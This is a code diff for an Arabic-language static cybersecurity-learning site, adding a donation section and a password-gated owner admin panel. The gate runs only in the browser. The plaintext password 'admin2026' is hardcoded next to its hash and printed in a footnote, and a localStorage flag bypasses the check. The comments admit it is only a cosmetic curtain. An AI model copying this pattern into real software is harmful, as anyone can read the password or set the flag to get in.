+      '<p>هذه الأكاديمية جهد شخصي في وقت فراغ، ولا يوجد أي محتوى مدفوع ولا تسجيل لا رسوم. إن أفادك المحتوى وتريد المساهمة في توسيعه، فتبرعك الصغير يصنع فرقًا كبيرًا.</p>' +
+      '<div class="cta">' + btnBlock + '</div>' +
+      '<div class="stats">' +
+        '<div class="stat"><b>0</b><span>رسوم أو اشتراكات</span></div>' +
+        '<div class="stat"><b>100%</b><span>من المحتوى مجاني</span></div>' +
+        '<div class="stat"><b>لا</b><span>تسجيل مطلوب</span></div>' +
+      '</div></section>' +
+    '<h2 class="sec">💰 أين يذهب الدعم؟</h2>' +
+    '<div class="tool"><div class="desc">أولوية استخدام الدعم: تكاليف الاستضافة والدومين، ثم إضافة وحدات جديدة، ثم أدوات تفاعلية إضافية.</div>' +
+    '<ul style="font-size:14px;color:var(--muted);padding-inline-start:22px;line-height:2.1">' +
+      '<li>🌐 استضافة أفضل ودومين خاص للموقع.</li>' +
+      '<li>📚 وحدات جديدة: التحليل الجنائي (Forensics)، أمن ICS/OT، الحوسبة السحابية.</li>' +
+      '<li>🧪 مختبرات تفاعلية أكثر داخل الصفحات.</li>' +
+      '<li>🫶 بقاء الموقع بدون أي إعلانات.</li>' +
+    '</ul></div>' +
+    '<h2 class="sec">🤝 طرق أخرى للمساندة دون مال</h2>' +
+    '<div class="note blue">شارك الموقع مع زميل يبدأ في الأمن السيبراني، وبلّغ عن أي خطأ أو نص عربي غير واضح كي نصلحه، واقترح وحدة تريد إضافتها — هذا دعم أثمن من المال.</div>' +
+    '<div class="footnote">التبرع اختياري بالكامل ولا يفتح أي امتياز داخل الدروس، والمحتوى متاح للجميع دون أي شروط تخص الدعم.</div>' +
+  '</div>';
+  var home = document.getElementById('donateHome');
+  home.onclick = function(e){ e.preventDefault(); var sb = document.getElementById('sbar'); if(sb){ sb.classList.remove('open'); } _showHome(); };
+}
+
+
+/* لوحة الإدارة — بوابة بكلمة مرور (مقارنة بصمة SHA-256، تُفحص محليًا في متصفحك)
+   لتبديل كلمة المرور: غيّر ADMIN_PASSWORD ثم أعد بناء الموقع.
+   تنبيه: هذه بوابة «ستارة» لمنطقة خاصة على موقع ثابت، وليست حماية خوادم — لا تخزّن هنا أسرارًا حقيقية. */
+var ADMIN_PASSWORD = 'admin2026';
+var ADMIN_HASH = '6051fc84a7a0d74c225fb18a496b09952da5642e60723ecae543298edd7d82d6';
+var ADMIN_OPEN_KEY = 'cyberacademy_admin_open';
+
+function sha256Hex(text){
+  return crypto.subtle.digest('SHA-256', new TextEncoder().encode(text)).then(function(buf){
+    var arr = new Uint8Array(buf); var s = '';
+    for(var i=0;i<arr.length;i++){ s += arr[i].toString(16).padStart(2,'0'); }
+    return s;
+  });
+}
+
+function showAdmin() {
+  window.scrollTo(0, 0);
+  var sb = document.getElementById('sbar'); if (sb) { sb.classList.remove('open'); }
+  highlightNavByGo('admin');
+  var view = document.getElementById('view');
+  var open = (function () { try { return JSON.parse(localStorage.getItem(ADMIN_OPEN_KEY) || 'false'); } catch (e) { return false; } })();
+  var back = '<div class="crumbs"><a href="#" id="adminHome">الرئيسية</a> / لوحة الإدارة</div>';
+  if (!open) {
+    view.innerHTML =
+      '<div class="page">' + back +
+      '<section class="hero"><span class="badge">🔒 منطقة خاصة</span><h2>لوحة الإدارة</h2>' +
+      '<p>أدخل كلمة المرور للدخول إلى لوحة تشغيل الموقع (إعداد رابط الدعم، قوائم مهام النشر، ومعلومات الملفات).</p>' +
+      '<div class="tool" style="margin-top:18px;max-width:420px">' +
+        '<input type="password" id="adminPw" placeholder="كلمة المرور" autocomplete="off">' +
+        '<button class="btn primary" id="adminBtn" style="width:100%">دخول</button>' +
+        '<div id="adminErr" style="margin-top:8px"></div>' +
+      '</div></section>' +
+      '<div class="footnote">كلمة المرور الافتراضية <code>admin2026</code> — غيّرها من الملف <code>ADMIN_PASSWORD</code> في هذه الوحدة. هذه بوابة على موقع ثابت؛ لا تضع فيها أسرارًا حساسة.</div>' +
+      '</div>';
+    hlAdminBindHome();
+    function tryIn() {
+      var el = document.getElementById('adminPw');
+      sha256Hex(el.value).then(function (h) {
+        if (h === ADMIN_HASH) {
+          try { localStorage.setItem(ADMIN_OPEN_KEY, 'true'); } catch (e) {}
+          showAdminPanel();
+        } else {
+          document.getElementById('adminErr').innerHTML = '<div class="note danger" style="margin:0">كلمة المرور غير صحيحة. حاول مرة أخرى.</div>';
+          el.value = ''; el.focus();
+        }
+      });
+    }
+    document.getElementById('adminBtn').onclick = tryIn;
+    document.getElementById('adminPw').onkeydown = function (e) { if (e.key === 'Enter') { tryIn(); } };
+    return;
+  }
+  showAdminPanel();
+}
+
+function showAdminPanel() {
+  var view = document.getElementById('view');
+  var donateSet = !!DONATE_URL;
+  view.innerHTML =
+    '<div class="page">' +
+    '<div class="crumbs"><a href="#" id="adminHome">الرئيسية</a> / لوحة الإدارة</div>' +
+
+    '<section class="hero"><span class="badge">⚙️ تشغيل الموقع</span><h2>لوحة الإدارة</h2>' +
+    '<p>هذه المنطقة للمالك فقط: هنا تُدار إعدادات الدعم وخطوات النشر وقوة الملفات.</p>' +
+    '<div class="cta"><button class="btn ghost small" id="adminLock">🔒 خروج من اللوحة</button></div></section>' +
+
+    '<div class="row" style="margin-bottom:22px">' +
+      '<div class="tool" style="flex:1"><div class="sechead"><span class="ico">♥</span><div><b>رابط الدعم</b><div style="color:var(--dim);font-size:12px">إظهاره للمستخدمين النهائيين</div></div>' +
+        '<div style="margin-top:10px;display:flex;align-items:center;gap:10px">' +
+          '<div style="flex:1;min-width:0">' +
+            '<div style="color:var(--muted);font-size:12px">الحالة الحالية: <b style="color:' + (donateSet ? 'var(--ok)' : 'var(--warn)') + '">' + (donateSet ? 'مُفعّل ✓' : 'غير مُفعّل — صفحة الدعم تعرض تنبيه «قريبًا»') + '</b></div>' +
+            '<div class="note blue" style="margin-top:8px;font-size:12.5px;line-height:1.7">لتفعيله: افتح <code>js/donate.js</code> واكتب رابطك في السطر <code>var DONATE_URL = \'\';</code> (مثل <code>\'https://www.paypal.me/YourName\'</code>)، ثم أعد بناء ونشر الموقع.</div>' +
+          '</div>' +
+        '</div>' +
+      '</div>' +
+
+      '<div class="tool" style="flex:1"><div class="sechead"><span class="ico">🚀</span><div><b>خطوات النشر</b><div style="color:var(--dim);font-size:12px">كيف تحدث التغييرات على الموقع</div></div>' +
+        '<div class="note" style="margin-top:10px;font-size:13px;line-height:2.0">' +
+          '<ol style="margin:0;padding-inline-start:22px">' +
+            '<li>عدّل ملف المحتوى داخل <code>js/</code> (الدروس/البطاقات/هذه اللوحة).</li>' +
+            '<li>نفّذ <code>node build.mjs</code> داخل مجلد <code>cyber-academy</code> — ينتج <code>index.html</code> وينسخه تلقائيًا إلى <code>deploy/assets/</code>.</li>' +
+            '<li>افحص الموقع محليًا قبل النشر.</li>' +
+            '<li>انشر مجلد <code>deploy</code> من لوحة الاستضافة، ثم حدّث الصفحة.</li>' +
+          '</ol>' +
+        '</div>' +
+      '</div>' +
+
+      '<div class="tool" style="flex:1"><div class="sechead"><span class="ico">📁</span><div><b>الأسرار وملفات التشغيل</b><div style="color:var(--dim);font-size:12px">مُدارة خارج الموقع</div></div>' +
+        '<div class="note warn" style="margin-top:10px;font-size:13px;line-height:2">أدخل أي مفاتيح API أو كلمات مرور حقيقية في لوحة أسرار الاستضافة نفسها أو في ملف متغيرات بيئية غير مرفوع للإنترنت — لا تضعها في ملفات <code>js/</code> المنشورة.</div>' +
+      '</div>' +
+    '</div>' +
+
+    '<h2 class="sec">🗂️ بيانات الزوار (في متصفحهم)</h2>' +
+    '<div class="tool"><div class="desc">تقدّم الدروس: <code>cyberacademy_v1</code>، البطاقات: <code>cyberacademy_study_v1</code>، حالة هذه اللوحة: <code>cyberacademy_admin_open</code>. جميعها محلية في متصفح الزائر ولا يصلها هذا الموقع.</div>' +
+    '<button class="btn ghost" id="adminClearLocal">أداة صيانة — امسح التقدّم المُحفوظ في متصفحي الحالي</button></div>' +
+
+    '<div class="footnote">اللوحة مخصّصة لك؛ لا يصل إليها أحد خارج دائرتك إلا بمشاركتك للرابط. لتغيير كلمة المرور عدّل <code>ADMIN_PASSWORD</code> و<code>ADMIN_HASH</code> في ملف اللوحة ثم أعد البناء.</div>' +
+  '</div>';
+  hlAdminBindHome();
+  document.getElementById('adminLock').onclick = function () {
+    try { localStorage.removeItem(ADMIN_OPEN_KEY); } catch (e) {}
+    showAdmin();
+  };
+  document.getElementById('adminClearLocal').onclick = function () {
+    try { localStorage.removeItem('cyberacademy_v1'); localStorage.removeItem('cyberacademy_study_v1'); } catch (e) {}
+    showAdminPanel();
+  };
+}
+
+function hlAdminBindHome() {
+  var home = document.getElementById('adminHome');
+  if (!home) { return; }
+  home.onclick = function (e) { e.preventDefault(); var s = document.getElementById('sbar'); if (s) { s.classList.remove('open'); } _showHome(); };
+}
+
+</script>
+</body>
+</html>
